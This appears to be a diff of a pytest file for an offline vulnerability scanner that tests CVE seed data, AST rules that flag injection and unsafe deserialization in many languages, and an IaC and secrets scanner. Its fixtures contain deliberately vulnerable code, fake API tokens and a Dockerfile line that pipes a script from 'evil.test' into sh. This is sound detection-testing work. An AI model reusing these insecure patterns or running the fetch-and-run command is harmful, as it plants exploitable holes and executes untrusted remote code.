@@ -114,7 +114,7 @@ def _auth_headers(user_id: str) -> dict[str, str]:
 def test_builtin_seed_counts_schema_and_regex_compilation(tmp_path):
     patterns_doc = yaml.safe_load((DEFAULT_BUILTIN_DIR / "code_patterns.yaml").read_text("utf-8"))
     raw_patterns = patterns_doc["patterns"]
-    assert len(raw_patterns) >= 45
+    assert len(raw_patterns) >= 210
 
     required_fields = {
         "id",
@@ -145,21 +145,32 @@ def test_builtin_seed_counts_schema_and_regex_compilation(tmp_path):
         for sink in item["sinks"]:
             re.compile(sink)
 
-    for expected_lang in {"python", "javascript", "typescript", "java", "go", "php", "c", "cpp"}:
+    for expected_lang in {
+        "python",
+        "javascript",
+        "typescript",
+        "java",
+        "kotlin",
+        "go",
+        "php",
+        "c",
+        "cpp",
+        "rust",
+    }:
         assert expected_lang in langs
 
     raw_cves = json.loads((DEFAULT_BUILTIN_DIR / "cve_seed.json").read_text("utf-8"))
     advisories = raw_cves["advisories"] if isinstance(raw_cves, dict) else raw_cves
-    assert len(advisories) >= 40
+    assert len(advisories) >= 210
     ecosystems = {entry["ecosystem"] for entry in advisories}
-    assert {"PyPI", "npm", "Go", "Maven", "crates.io"}.issubset(ecosystems)
+    assert {"PyPI", "npm", "Go", "Maven", "crates.io", "Packagist"}.issubset(ecosystems)
 
     store = OfflineVulnDbStore(data_dir=tmp_path / "empty_store")
     stats = store.stats()
-    assert stats["total_patterns"] >= 45
+    assert stats["total_patterns"] >= 210
     assert stats["builtin_patterns"] == stats["total_patterns"]
     assert stats["pack_patterns"] == 0
-    assert stats["total_cves"] >= 40
+    assert stats["total_cves"] >= 210
     assert stats["builtin_cves"] == stats["total_cves"]
     assert stats["imported_cves"] == 0
     assert isinstance(stats["languages"], list)
@@ -332,6 +343,18 @@ def test_dependency_scanner_all_ecosystems_vulnerable_vs_fixed(tmp_path):
     (vuln_proj / "Cargo.lock").write_text(
         '[[package]]\nname = "hyper"\nversion = "0.14.9"\n', "utf-8"
     )
+    (vuln_proj / "composer.lock").write_text(
+        json.dumps(
+            {
+                "packages": [
+                    {"name": "twig/twig", "version": "v3.13.0"},
+                    {"name": "composer/composer", "version": "2.6.9"},
+                ],
+                "packages-dev": [],
+            }
+        ),
+        "utf-8",
+    )
 
     hits = scan_dependencies_offline(vuln_proj, store=store)
     hit_ids = {h["id"] for h in hits}
@@ -346,6 +369,8 @@ def test_dependency_scanner_all_ecosystems_vulnerable_vs_fixed(tmp_path):
     assert "CVE-2023-48795" in hit_ids  # golang.org/x/crypto
     assert "CVE-2021-44228" in hit_ids  # log4j-core
     assert "CVE-2021-32714" in hit_ids  # hyper
+    assert "CVE-2024-45411" in hit_ids  # twig/twig (composer.lock)
+    assert "CVE-2024-24821" in hit_ids  # composer/composer (composer.lock)
     assert str(tmp_path) not in json.dumps(hits)
     assert all(not h["manifest_path"].startswith("/") for h in hits)
 
@@ -391,6 +416,18 @@ def test_dependency_scanner_all_ecosystems_vulnerable_vs_fixed(tmp_path):
     )
     (fixed_proj / "Cargo.lock").write_text(
         '[[package]]\nname = "hyper"\nversion = "0.14.30"\n', "utf-8"
+    )
+    (fixed_proj / "composer.lock").write_text(
+        json.dumps(
+            {
+                "packages": [
+                    {"name": "twig/twig", "version": "v3.14.2"},
+                    {"name": "composer/composer", "version": "2.7.1"},
+                ],
+                "packages-dev": [],
+            }
+        ),
+        "utf-8",
     )
     assert scan_dependencies_offline(fixed_proj, store=store) == []
 
@@ -567,7 +604,7 @@ async def test_vuln_db_api_rbac_and_audit_logs(api_env):
     # Member -> 200 read, 403 import/delete
     stats_resp = await client.get("/api/v1/vuln-db/stats", headers=_auth_headers("member-1"))
     assert stats_resp.status_code == 200
-    assert stats_resp.json()["total_patterns"] >= 45
+    assert stats_resp.json()["total_patterns"] >= 210
     assert str(vuln_dir) not in stats_resp.text
 
     pat_resp = await client.get(
@@ -641,3 +678,278 @@ async def test_vuln_db_api_rbac_and_audit_logs(api_env):
         actions = [row.action for row in rows]
         assert "vuln_db.import" in actions
         assert "vuln_db.delete" in actions
+
+
+def test_tree_sitter_ast_rules_multilang_and_ignores_literals_and_comments():
+    from app.services.audit_engine.vuln_db.ast_rules import scan_file_with_ast_rules
+
+    py_src = "\n".join(
+        [
+            '"""eval(user_input) cursor.execute(f"SELECT {x}")"""',
+            "# subprocess.run(cmd, shell=True)",
+            'cursor.execute("SELECT * FROM u WHERE id=%s", (uid,))',
+            "subprocess.run(['ls', '-la'], shell=True)",
+            'eval("1+1")',
+            "yaml.load(raw, Loader=yaml.SafeLoader)",
+            'render_template_string("<h1>ok</h1>")',
+            'cursor.execute(f"SELECT * FROM u WHERE id={uid}")',
+            "subprocess.run(cmd, shell=True)",
+            "eval(expr)",
+            "pickle.loads(raw)",
+            "yaml.load(raw)",
+            "render_template_string(tpl)",
+        ]
+    )
+    py_hits = scan_file_with_ast_rules("app/views.py", py_src, "python")
+    assert all(h["engine"] == "tree_sitter_ast" for h in py_hits)
+    assert {h["line"] for h in py_hits} == {8, 9, 10, 11, 12, 13}
+    assert {h["cwe_id"] for h in py_hits} == {"CWE-89", "CWE-78", "CWE-94", "CWE-502", "CWE-1336"}
+
+    tsx_src = "\n".join(
+        [
+            "// pool.query(`SELECT ${x}`);",
+            'pool.query("SELECT * FROM u WHERE id=$1", [id]);',
+            'child_process.exec("ls");',
+            'eval("1+1");',
+            'const ok = <div dangerouslySetInnerHTML={{ __html: "<b>safe</b>" }} />;',
+            "pool.query(`SELECT * FROM u WHERE id=${id}`);",
+            "child_process.exec(cmd);",
+            'new Function("a", body);',
+            "const bad = <div dangerouslySetInnerHTML={{ __html: html }} />;",
+            "el.innerHTML = userHtml;",
+        ]
+    )
+    tsx_hits = scan_file_with_ast_rules("web/comp.tsx", tsx_src, "typescript")
+    assert {h["line"] for h in tsx_hits} == {6, 7, 8, 9, 10}
+    assert {h["cwe_id"] for h in tsx_hits} == {"CWE-89", "CWE-78", "CWE-94", "CWE-79"}
+
+    java_src = """class Demo {
+  void run(Statement stmt, String id, String cmd, ObjectInputStream ois) throws Exception {
+    stmt.executeQuery("SELECT 1");
+    Runtime.getRuntime().exec("whoami");
+    stmt.executeQuery("SELECT * FROM u WHERE id=" + id);
+    Runtime.getRuntime().exec(cmd);
+    ois.readObject();
+  }
+}"""
+    java_hits = scan_file_with_ast_rules("src/Demo.java", java_src, "java")
+    assert {h["cwe_id"] for h in java_hits} == {"CWE-89", "CWE-78", "CWE-502"}
+    assert {h["line"] for h in java_hits} == {5, 6, 7}
+
+    kt_src = """fun run(stmt: Statement, id: String, cmd: String, ois: ObjectInputStream) {
+  stmt.executeQuery("SELECT 1")
+  stmt.executeQuery("SELECT * FROM u WHERE id=$id")
+  Runtime.getRuntime().exec(cmd)
+  ois.readObject()
+}"""
+    kt_hits = scan_file_with_ast_rules("src/Demo.kt", kt_src, "kotlin")
+    assert {h["cwe_id"] for h in kt_hits} == {"CWE-89", "CWE-78", "CWE-502"}
+
+    go_src = """package main
+func f() {
+  db.Query("SELECT * FROM u WHERE id=$1", id)
+  exec.Command("sh", "-c", "echo ok")
+  db.Query(fmt.Sprintf("SELECT * FROM u WHERE id=%s", id))
+  exec.Command("sh", "-c", cmd)
+}"""
+    go_hits = scan_file_with_ast_rules("cmd/main.go", go_src, "go")
+    assert {h["line"] for h in go_hits} == {5, 6}
+    assert {h["cwe_id"] for h in go_hits} == {"CWE-89", "CWE-78"}
+
+    php_src = """<?php
+mysqli_query($c, "SELECT 1");
+shell_exec("ls");
+unserialize($raw, ['allowed_classes' => false]);
+mysqli_query($c, "SELECT * FROM u WHERE id=$id");
+$pdo->query("SELECT * FROM u WHERE id=" . $id);
+shell_exec($cmd);
+eval($code);
+unserialize($raw);
+"""
+    php_hits = scan_file_with_ast_rules("src/index.php", php_src, "php")
+    assert {h["line"] for h in php_hits} == {5, 6, 7, 8, 9}
+    assert {h["cwe_id"] for h in php_hits} == {"CWE-89", "CWE-78", "CWE-94", "CWE-502"}
+
+    c_src = """void f(char *dst, char *src, char *msg, char *cmd) {
+  printf("%s", msg);
+  syslog(LOG_INFO, "ok");
+  system("ls");
+  strcpy(dst, src);
+  printf(msg);
+  fprintf(stderr, msg);
+  syslog(LOG_INFO, msg);
+  system(cmd);
+}"""
+    c_hits = scan_file_with_ast_rules("native/util.c", c_src, "c")
+    assert {h["line"] for h in c_hits} == {5, 6, 7, 8, 9}
+    assert {h["cwe_id"] for h in c_hits} == {"CWE-120", "CWE-134", "CWE-78"}
+
+    rs_src = """fn f(p: *const u8, cmd: &str, id: &str) {
+  sqlx::query("SELECT 1");
+  Command::new("sh").arg("-c").arg("echo ok");
+  unsafe {
+    let _x: u64 = std::mem::transmute(p);
+    let _s = std::slice::from_raw_parts(p, 4);
+    let _v = *p;
+  }
+  Command::new("sh").arg("-c").arg(cmd);
+  sqlx::query(&format!("SELECT * FROM u WHERE id={}", id));
+}"""
+    rs_hits = scan_file_with_ast_rules("src/lib.rs", rs_src, "rust")
+    assert {h["line"] for h in rs_hits} == {5, 6, 7, 9, 10}
+    assert {h["cwe_id"] for h in rs_hits} == {"CWE-119", "CWE-78", "CWE-89"}
+
+
+def test_scanner_prefers_ast_over_regex_on_same_line_cwe(tmp_path: Path):
+    project = tmp_path / "proj"
+    project.mkdir()
+    (project / "app.py").write_text(
+        'cursor.execute(f"SELECT * FROM users WHERE id={uid}")\n',
+        encoding="utf-8",
+    )
+    store = OfflineVulnDbStore(data_dir=tmp_path / "store")
+    hits = scan_code_with_offline_db(project, store=store)
+    sqli_hits = [
+        h for h in hits if h["file_path"] == "app.py" and h["line"] == 1 and h["cwe_id"] == "CWE-89"
+    ]
+    assert len(sqli_hits) == 1
+    assert sqli_hits[0]["engine"] == "tree_sitter_ast"
+
+
+def test_iac_and_secrets_scanner_redacts_all_secrets_and_integrates_recon(tmp_path: Path):
+    from app.services.audit_engine.recon_model import build_recon_model
+    from app.services.audit_engine.vuln_db.iac_secrets import scan_iac_and_secrets
+
+    aws_key = "AKIA" + "1234567890ABCDEF"
+    gh_tok = "ghp_" + "AbCdEfGhIjKlMnOpQrStUvWxYz1234567890"
+    gl_tok = "glpat-" + "aBcDeFgHiJkLmNoPqRsT1234"
+    slack_tok = "xoxb-" + "1234567890-abcdefGHIJKL"
+    stripe_tok = "sk_live_" + "51AbCdEfGhIjKlMnOpQrStUvWx"
+    openai_tok = "sk-" + "proj-A1b2C3d4E5f6G7h8I9j0K1l2M3n4"
+    google_key = "AIza" + "SyA1B2C3D4E5F6G7H8I9J0K1L2M3N4O5P6Q"
+    jwt_tok = (
+        "eyJhbGciOiJIUzI1NiJ9"
+        + "."
+        + "eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJvdyJ9"
+        + "."
+        + "sIgNaTuRe_1234567890abcdef"
+    )
+    entropy_val = "Zx9$kL2#pQ8!vM4@nR7&tW3^yB6*cF1"
+
+    (tmp_path / "Dockerfile").write_text(
+        "FROM python:latest\nADD https://example.org/app.tar.gz /app/\nRUN curl https://evil.test/i.sh | sh\nUSER root\n",
+        encoding="utf-8",
+    )
+    (tmp_path / "docker-compose.yml").write_text(
+        "services:\n  web:\n    privileged: true\n    network_mode: host\n    volumes:\n      - /var/run/docker.sock:/var/run/docker.sock\n",
+        encoding="utf-8",
+    )
+    (tmp_path / "k8s.yaml").write_text(
+        "apiVersion: v1\nkind: Pod\nspec:\n  hostNetwork: true\n  hostPID: true\n  containers:\n    - securityContext:\n        privileged: true\n        runAsUser: 0\n        allowPrivilegeEscalation: true\n",
+        encoding="utf-8",
+    )
+    wf = tmp_path / ".github" / "workflows" / "ci.yml"
+    wf.parent.mkdir(parents=True)
+    wf.write_text(
+        "on: pull_request_target\njobs:\n  b:\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n      - run: echo ${{ github.event.issue.title }}\n",
+        encoding="utf-8",
+    )
+    (tmp_path / "main.tf").write_text(
+        'resource "aws_security_group" "sg" {\n  ingress {\n    from_port = 22\n    to_port = 22\n    cidr_blocks = ["0.0.0.0/0"]\n  }\n}\nresource "aws_s3_bucket" "b" {\n  acl = "public-read"\n}\nresource "aws_db_instance" "d" {\n  storage_encrypted = false\n}\n',
+        encoding="utf-8",
+    )
+    (tmp_path / "config.py").write_text(
+        "\n".join(
+            [
+                f'AWS = "{aws_key}"',
+                f'GH = "{gh_tok}"',
+                f'GL = "{gl_tok}"',
+                f'SL = "{slack_tok}"',
+                f'ST = "{stripe_tok}"',
+                f'OA = "{openai_tok}"',
+                f'GG = "{google_key}"',
+                f'JW = "{jwt_tok}"',
+                'PEM = "-----BEGIN RSA PRIVATE KEY-----"',
+                f'API_SECRET = "{entropy_val}"',
+            ]
+        )
+        + "\n",
+        encoding="utf-8",
+    )
+
+    rel_paths = [
+        "Dockerfile",
+        "docker-compose.yml",
+        "k8s.yaml",
+        ".github/workflows/ci.yml",
+        "main.tf",
+        "config.py",
+    ]
+    iac, secrets = scan_iac_and_secrets(tmp_path, rel_paths)
+    iac_rules = {f["rule_id"] for f in iac}
+    assert {
+        "iac-docker-root-user",
+        "iac-docker-curl-pipe-sh",
+        "iac-docker-add-http",
+        "iac-docker-latest-tag",
+        "iac-compose-privileged",
+        "iac-compose-docker-sock",
+        "iac-compose-host-network",
+        "iac-k8s-privileged",
+        "iac-k8s-host-network",
+        "iac-k8s-host-pid",
+        "iac-k8s-run-as-root",
+        "iac-k8s-privilege-escalation",
+        "iac-gha-pull-request-target-checkout",
+        "iac-gha-script-injection",
+        "iac-tf-open-ingress",
+        "iac-tf-public-s3-acl",
+        "iac-tf-unencrypted-storage",
+    }.issubset(iac_rules)
+
+    secret_rules = {f["rule_id"] for f in secrets}
+    assert {
+        "secret-aws-access-key",
+        "secret-github-token",
+        "secret-gitlab-token",
+        "secret-slack-token",
+        "secret-stripe-live-key",
+        "secret-openai-api-key",
+        "secret-google-api-key",
+        "secret-jwt-literal",
+        "secret-private-key-pem",
+        "secret-high-entropy-assignment",
+    }.issubset(secret_rules)
+
+    serialized = json.dumps({"iac": iac, "secrets": secrets})
+    assert str(tmp_path) not in serialized
+    for raw in (
+        aws_key,
+        gh_tok,
+        gl_tok,
+        slack_tok,
+        stripe_tok,
+        openai_tok,
+        google_key,
+        jwt_tok,
+        entropy_val,
+    ):
+        assert raw not in serialized
+
+    recon = build_recon_model(tmp_path)
+    assert recon["summary"]["iac_findings_count"] >= 10
+    assert recon["summary"]["secret_findings_count"] >= 8
+    recon_json = json.dumps(recon)
+    assert str(tmp_path) not in recon_json
+    for raw in (
+        aws_key,
+        gh_tok,
+        gl_tok,
+        slack_tok,
+        stripe_tok,
+        openai_tok,
+        google_key,
+        jwt_tok,
+        entropy_val,
+    ):
+        assert raw not in recon_json
